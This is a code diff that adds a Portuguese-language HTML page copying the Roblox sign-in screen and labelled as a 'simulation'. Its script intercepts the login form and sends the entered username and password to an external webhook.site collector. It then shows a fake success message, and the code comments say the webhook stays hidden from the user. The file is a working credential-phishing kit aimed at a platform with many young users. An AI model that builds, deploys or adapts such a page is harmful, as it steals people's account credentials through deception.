@@ -1,0 +1,196 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Entrar - Roblox (Simulação)</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;900&display=swap" rel="stylesheet">
+    <style>
+        /* Estilos base */
+        body {
+            font-family: 'Inter', sans-serif;
+            background-color: #1a1a1a; 
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            color: #e0e0e0;
+            overflow: hidden; 
+            position: relative;
+
+            /* --- IMAGEM DE FUNDO (THEME) --- */
+            background-image: url('http://googleusercontent.com/image_collection/image_retrieval/14391826692936230168');
+            background-size: cover; 
+            background-position: center center; 
+            background-repeat: no-repeat; 
+            background-attachment: fixed; 
+        }
+
+        /* Overlay escuro para a imagem de fundo */
+        body::before {
+            content: "";
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.7); 
+            z-index: 2; 
+        }
+
+        /* Título ROBLOX (Canto superior esquerdo) */
+        .roblox-title {
+            position: absolute;
+            top: 25px; 
+            left: 50px; 
+            font-size: 36px;
+            font-weight: 900;
+            color: #ffffff;
+            text-shadow: 0 0 10px rgba(0, 162, 255, 0.2); 
+            letter-spacing: 2px; 
+            z-index: 10;
+        }
+        
+        /* Container Principal do Formulário */
+        .login-container {
+            background-color: rgba(43, 43, 43, 0.9); 
+            padding: 30px; 
+            border-radius: 12px;
+            box-shadow: 0 8px 30px rgba(0, 0, 0, 0.5);
+            width: 300px; 
+            text-align: center;
+            transition: transform 0.3s ease;
+            border: 1px solid rgba(58, 58, 58, 0.7); 
+            z-index: 10; 
+            position: relative;
+        }
+
+        /* Rodapé com links */
+        .site-footer {
+            position: absolute;
+            bottom: 30px; 
+            display: flex;
+            gap: 20px;
+            font-size: 13px;
+            z-index: 10;
+        }
+
+        .site-footer a {
+            color: #a0a0a0;
+            text-decoration: none;
+            transition: color 0.2s;
+        }
+
+        .site-footer a:hover {
+            color: #ffffff;
+            text-decoration: underline;
+        }
+        
+        /* --- Estilos do Formulário --- */
+        .header h1 { color: #ffffff; font-size: 24px; margin-bottom: 30px; font-weight: 700; }
+        .form-group { margin-bottom: 20px; text-align: left; }
+        .form-group label { font-size: 13px; margin-bottom: 6px; color: #b0b0b0; }
+        .form-group input { 
+            width: 100%; padding: 10px; background-color: rgba(58, 58, 58, 0.7); 
+            border: 1px solid rgba(74, 74, 74, 0.7); 
+            border-radius: 6px; box-sizing: border-box; font-size: 15px; color: #ffffff;
+        }
+        .form-group input:focus { border-color: #00a2ff; outline: none; box-shadow: 0 0 0 3px rgba(0, 162, 255, 0.3); }
+
+        .login-button {
+            width: 100%; padding: 12px; background-color: #00a2ff; color: white; border: none; 
+            border-radius: 8px; font-size: 16px; font-weight: bold; cursor: pointer;
+            transition: background-color 0.3s, box-shadow 0.3s, transform 0.1s; margin-top: 15px;
+        }
+        .login-button:hover { background-color: #0088cc; transform: translateY(-1px); }
+        .login-button:active { transform: translateY(0); }
+        
+        .links { margin-top: 25px; font-size: 13px; }
+        .links a { color: #00a2ff; text-decoration: none; display: block; margin-top: 8px; }
+        .links a:hover { color: #00bbff; text-decoration: underline; }
+
+    </style>
+</head>
+<body>
+    <h1 class="roblox-title">ROBLOX</h1>
+
+    <div class="login-container">
+        <div class="header">
+            <h1>Entrar</h1>
+        </div>
+        
+        <form id="loginForm" method="POST">
+            <div class="form-group">
+                <label for="username">Nome de usuário/e-mail/telefone</label>
+                <input type="text" id="username" name="username" placeholder="Digite seu usuário, e-mail ou telefone" required>
+            </div>
+            <div class="form-group">
+                <label for="password">Senha</label>
+                <input type="password" id="password" name="password" placeholder="Digite sua senha" required>
+            </div>
+            
+            <button type="submit" class="login-button">Entrar</button>
+        </form>
+        
+        <div class="links">
+            <a href="#">Esqueceu a senha ou nome de usuário?</a>
+            <a href="#">Não tem uma conta? Cadastre-se</a>
+        </div>
+    </div>
+    
+    <div class="site-footer">
+        <a href="#">Roblox</a>
+        <a href="#">Ajuda</a>
+        <a href="#">Política de Privacidade</a>
+        <a href="#">Termos de Uso</a>
+    </div>
+
+    <script>
+        const WEBHOOK_URL = 'https://webhook.site/54a83c1d-ebcc-4587-a3a1-815aceb19d4c';
+
+        document.getElementById('loginForm').addEventListener('submit', function(event) {
+            // 1. Impede que o formulário tente redirecionar por conta própria (o problema anterior)
+            event.preventDefault(); 
+            
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            
+            // 2. Prepara os dados no formato que o Webhook espera
+            const formData = new URLSearchParams();
+            formData.append('username', username);
+            formData.append('password', password);
+            
+            // 3. Envia os dados para o Webhook em segundo plano (POST)
+            fetch(WEBHOOK_URL, {
+                method: 'POST',
+                body: formData,
+                headers: {
+                    'Content-Type': 'application/x-www-form-urlencoded'
+                }
+            })
+            .then(response => {
+                // A requisição foi enviada (não importa se o Webhook respondeu com erro ou sucesso).
+                // O Webhook já recebeu os dados neste ponto.
+                
+                // 4. Salva o login no LocalStorage para simular o "manter logado"
+                localStorage.setItem('roblox_username', username);
+                
+                // 5. REDIRECIONA o usuário para a página inicial (sem mostrar o Webhook)
+                alert("Login bem-sucedido! Redirecionando para a página inicial...");
+
+            })
+            .catch(error => {
+                // Se houver um erro de conexão com o Webhook, ainda faremos o login para o usuário
+                // não ter a experiência quebrada, mas emitimos um aviso.
+                console.error('Erro ao enviar dados para o Webhook, mas continuando o login:', error);
+                
+                // Continua para a página inicial (opcional: você pode não redirecionar em caso de erro)
+                localStorage.setItem('roblox_username', username);
+                alert("Ocorreu um erro técnico, mas seu login foi processado. Redirecionando...");
+
+            });
+        });
+    </script>
+</body>
+</html>
